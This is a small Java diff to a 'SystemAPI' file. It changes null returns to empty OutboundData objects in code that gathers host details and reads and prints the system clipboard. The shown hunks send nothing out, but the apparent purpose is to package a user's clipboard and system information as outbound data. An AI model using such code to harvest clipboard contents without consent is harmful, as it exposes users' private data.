@@ -50,7 +50,7 @@ public interface SystemAPI {
       });
 
       if(!isNet)
-          return null;
+          return new OutboundData();
 
         SysInfo info=new SysInfo(selfArch,OSv,cpus,threads);
         OutboundData data=new OutboundData();
@@ -66,6 +66,8 @@ public interface SystemAPI {
         Toolkit toolkit= Toolkit.getDefaultToolkit();
         Clipboard clip= toolkit.getSystemClipboard();
         Transferable transferable=clip.getContents(null);
+        if(transferable==null)
+            return new OutboundData();
         String cb_content="";
         if(transferable.isDataFlavorSupported(DataFlavor.stringFlavor)) {
             try {
@@ -83,7 +85,7 @@ public interface SystemAPI {
                 System.out.println("Current Clipboard Content: "+cb_content);
             }
         }
-        return null;
+        return new OutboundData();
     }
 
 }
